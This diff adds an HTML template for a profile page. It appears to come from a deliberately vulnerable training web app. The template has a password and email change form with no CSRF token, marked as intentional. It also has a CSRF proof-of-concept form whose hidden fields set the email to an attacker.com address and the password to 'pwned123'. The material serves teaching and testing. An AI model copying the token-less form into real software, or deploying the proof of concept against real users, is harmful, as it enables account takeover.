@@ -1,0 +1,41 @@
+{% extends "base.html" %}
+{% block title %}Profile{% endblock %}
+{% block content %}
+<div class="card">
+  <h2>Profile <span class="vuln-badge">VULN-7: CSRF</span></h2>
+
+  {% if success %}
+  <div class="alert alert-success">{{ success }}</div>
+  {% endif %}
+
+  <p style="margin-bottom:1rem; color:#555">
+    <strong>Username:</strong> {{ user.username }}<br>
+    <strong>Balance:</strong> ${{ "%.2f"|format(user.balance) }}<br>
+    <strong>Role:</strong> {% if user.is_admin %}Administrator{% else %}User{% endif %}
+  </p>
+
+  <!-- [VULN-7] No CSRF token — any cross-origin form can change email/password -->
+  <form method="POST" action="/profile">
+    <label>Email</label>
+    <input type="email" name="email" value="{{ user.email or '' }}">
+
+    <label>New Password</label>
+    <input type="password" name="password" placeholder="Enter new password">
+
+    <button type="submit" class="btn btn-primary">Save Changes</button>
+  </form>
+</div>
+
+<div class="card" style="border:1px dashed #e94560">
+  <h2>CSRF PoC (same origin simulation)</h2>
+  <p style="font-size:.85rem; color:#888; margin-bottom:1rem">
+    This form simulates a cross-origin CSRF attack. In a real attack, this would be
+    hosted on <code>http://attacker.com</code> and auto-submitted via JavaScript.
+  </p>
+  <form method="POST" action="/profile">
+    <input type="hidden" name="email" value="hacked@attacker.com">
+    <input type="hidden" name="password" value="pwned123">
+    <button type="submit" class="btn btn-danger">Simulate CSRF Attack</button>
+  </form>
+</div>
+{% endblock %}
